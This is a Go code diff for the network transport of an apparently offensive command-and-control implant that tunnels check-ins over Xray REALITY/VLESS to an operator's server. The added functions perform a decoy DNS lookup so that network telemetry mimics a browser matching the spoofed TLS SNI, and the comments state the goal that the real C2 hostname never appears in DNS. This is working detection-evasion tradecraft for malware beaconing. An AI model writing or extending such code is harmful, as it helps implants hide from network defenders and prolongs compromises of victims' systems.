@@ -25,6 +25,38 @@ type TransportConfig struct {
 	DestPort uint16 // VLESS destination port (typically 5000)
 }
 
+// decoyLookupTimeout bounds the best-effort DNS resolution of the decoy
+// domain. The lookup exists to produce browser-like DNS telemetry ahead of
+// the TLS connection, so it must never delay the connection for long or
+// block it on failure.
+var decoyLookupTimeout = 5 * time.Second
+
+// resolveDecoyAddresses resolves a hostname with the system resolver.
+// Injectable for tests.
+var resolveDecoyAddresses = func(ctx context.Context, host string) ([]string, error) {
+	return net.DefaultResolver.LookupHost(ctx, host)
+}
+
+// dialEdgeConnection dials the Xray REALITY listener. Injectable for tests.
+var dialEdgeConnection = func(ctx context.Context, addr string) (net.Conn, error) {
+	return (&net.Dialer{}).DialContext(ctx, "tcp", addr)
+}
+
+// lookupDecoy resolves the decoy domain so DNS telemetry matches the TLS
+// SNI the way a real browser behaves. The answers are intentionally not
+// used for dialing: the edge address is the operator's listener, not the
+// decoy's IP. The lookup is best effort; a missing name or a failed
+// resolution is ignored so an isolated network without DNS cannot break
+// check-ins, and the real C2 hostname never appears in DNS.
+func lookupDecoy(ctx context.Context, serverName string) {
+	if serverName == "" {
+		return
+	}
+	lookupCtx, cancel := context.WithTimeout(ctx, decoyLookupTimeout)
+	defer cancel()
+	_, _ = resolveDecoyAddresses(lookupCtx, serverName)
+}
+
 // vlessConn wraps a REALITY UConn and lazily strips the VLESS response header
 // on the first Read. Xray buffers the VLESS response header until it has
 // downlink data. If we tried to read it in DialContext, the HTTP request that
@@ -76,7 +108,15 @@ func (v *vlessConn) Read(b []byte) (int, error) {
 func NewHTTPTransport(cfg *TransportConfig) *http.Transport {
 	return &http.Transport{
 		DialContext: func(ctx context.Context, network, addr string) (net.Conn, error) {
-			tcpConn, err := (&net.Dialer{}).DialContext(ctx, "tcp", cfg.VPS)
+			// Resolve the decoy domain before dialing so DNS telemetry
+			// matches the TLS SNI the way a browser behaves. Best effort:
+			// the answers are not dialed, and failures never block the
+			// edge connection.
+			if cfg.Reality != nil {
+				lookupDecoy(ctx, cfg.Reality.ServerName)
+			}
+
+			tcpConn, err := dialEdgeConnection(ctx, cfg.VPS)
 			if err != nil {
 				return nil, fmt.Errorf("reality transport: tcp dial %s: %w", cfg.VPS, err)
 			}
